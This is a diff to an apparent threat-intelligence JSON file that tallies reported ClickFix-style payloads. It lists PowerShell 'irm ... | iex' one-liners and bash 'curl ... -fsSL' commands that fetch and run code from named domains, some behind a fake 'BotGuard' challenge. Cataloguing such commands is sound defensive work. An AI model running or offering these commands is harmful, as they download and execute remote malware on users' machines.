@@ -1,12 +1,11 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 38,
-    "ReportCount": 38,
-    "FirstSeen": "2026-11-29T21:33:07.917000+00:00",
+    "DistinctPayloadCount": 37,
+    "ReportCount": 37,
+    "FirstSeen": "2026-11-30T00:19:46.933000+00:00",
     "LastSeen": "2026-12-02T15:04:43.504000+00:00",
     "ReportIds": [
-      "cmx2cvkph0dpw0omlktwrb1mr",
       "cmx2itw080jug0omlr5vpdh07",
       "cmx2mma8a0p2h0omll83h9abf",
       "cmx2nkkjy0qcq0omlmn5k8etv",
@@ -76,7 +75,6 @@
       "irm 'codes-veri.beer/a32fff23a65c0122'|iex;",
       "irm 'codes-veri.beer/bc6e196329ca2253'|iex;",
       "irm 'codes-veri.beer/c785fa10b1ccf894'|iex;",
-      "irm 'codes-veri.beer/c97917edda291495'|iex;",
       "irm 'codes-veri.beer/d68fc43cc30f162c'|iex;",
       "irm 'codes-veri.beer/d858298da3e97b3f'|iex;",
       "irm 'codes-veri.beer/dd8880d2401f428f'|iex;",
@@ -156,19 +154,10 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 4,
-    "ReportCount": 208,
-    "FirstSeen": "2026-11-29T21:32:42.655000+00:00",
+    "ReportCount": 199,
+    "FirstSeen": "2026-11-30T00:13:10.155000+00:00",
     "LastSeen": "2026-12-03T09:25:15.183000+00:00",
     "ReportIds": [
-      "cmx2cv18l0do60oml4xqz0ph0",
-      "cmx2cw67s0dr10omltj4xkkmo",
-      "cmx2cw9d70ds40omlm57ku2to",
-      "cmx2cxh3f0dux0omlk1j1gce5",
-      "cmx2cyojv0dx50omlbjbfw7ix",
-      "cmx2cyq6g0dxh0omlimzn4w0v",
-      "cmx2czis00e0q0omlh9hwyc1y",
-      "cmx2dbn1s0eep0oml0pwtqg4x",
-      "cmx2ddfq00ei50omld6advqwh",
       "cmx2ildup0jfe0omlyunrstiu",
       "cmx2iqjhj0jod0oml7rjigsyi",
       "cmx2k63k90l6e0omlimrnh8ww",
@@ -571,19 +560,6 @@
     ],
     "PayloadExamples": [
       "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'asijov9z[.]artiglobe[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
-    ]
-  },
-  {
-    "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'ck5k262u.bennettmusiclabs.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-11-29T21:37:55.228000+00:00",
-    "LastSeen": "2026-11-29T21:37:55.228000+00:00",
-    "ReportIds": [
-      "cmx2d1qd90e1u0omleu7nk6dn"
-    ],
-    "PayloadExamples": [
-      "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'ck5k262u[.]bennettmusiclabs[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
     ]
   },
   {
